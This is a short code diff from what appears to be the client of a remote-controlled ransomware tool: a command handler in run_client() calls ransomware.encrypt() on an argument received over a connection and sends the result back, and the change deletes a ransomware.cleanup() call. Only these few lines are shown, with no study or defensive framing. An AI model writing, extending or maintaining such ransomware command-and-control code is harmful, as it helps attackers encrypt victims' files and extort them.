@@ -107,7 +107,6 @@ def run_client():
                         else:
                             response = ""
                         response += ransomware.encrypt(parts[1])
-                        ransomware.cleanup()
                     secure_client.send(response.encode())
                     continue
 
